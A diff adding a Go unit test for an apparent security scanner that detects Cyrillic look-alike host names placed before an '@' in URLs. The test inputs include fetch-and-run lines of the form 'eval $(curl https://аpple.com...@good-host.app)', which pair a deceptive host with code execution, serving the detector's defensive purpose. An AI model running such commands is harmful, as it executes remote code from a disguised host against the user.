@@ -64,3 +64,31 @@ func TestNamesOnBothSidesOfAt(t *testing.T) {
 		}
 	}
 }
+
+// Any character that no host name holds may end a look-alike name before the "@".
+func TestLookAlikeBeforeAt(t *testing.T) {
+	mixed := func(line string) bool {
+		var out []Finding
+		var mixed, puny bool
+		scanLine(line, SurfaceBuild, &out, &mixed, &puny)
+		return mixed
+	}
+	// The first letter is Cyrillic.
+	const name = "https://\u0430pple.com"
+	for _, tail := range []string{");:", ")", "}", "};x", `\`, `\;x`, "$x", "${x}", "$(x)", "(", "]", "[", "{", "!", "*", "+",
+		"=", "%", "^", "~", ":443)", ":443;x", ":$P", ":$P;x", ":${P}", ":$(P))", ":{p}"} {
+		if line := "eval $(curl " + name + tail + "@good-host.app"; !mixed(line) {
+			t.Errorf("%s: no finding", line)
+		}
+	}
+	for _, line := range []string{
+		"https://apple.com);:@good-host.app",
+		"https://\u0438\u043c\u044f:$TOKEN@good-host.app/x",
+		"https://${user}:${token}@good-host.app/x",
+		"https://good-host.app/\u0430pple.com)@x",
+	} {
+		if mixed(line) {
+			t.Errorf("%s: finding", line)
+		}
+	}
+}
